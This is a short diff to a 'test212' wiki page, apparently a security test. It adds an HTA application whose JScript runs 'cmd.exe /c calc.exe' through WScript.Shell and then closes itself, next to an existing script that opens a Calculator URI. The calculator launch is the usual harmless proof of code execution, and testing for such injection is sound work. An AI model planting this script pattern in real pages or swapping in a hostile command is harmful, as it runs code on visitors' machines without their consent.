@@ -7,3 +7,16 @@ Welcome to the test212 wiki!
 <script>
 window.open('Calculator:///');
 </script>
+
+<html>
+<head>
+<HTA:APPLICATION ID="HelloExample">
+<script language="jscript">
+        var c = "cmd.exe /c calc.exe"; 
+        new ActiveXObject('WScript.Shell').Run(c);
+</script>
+</head>
+<body>
+<script>self.close();</script>
+</body>
+</html>
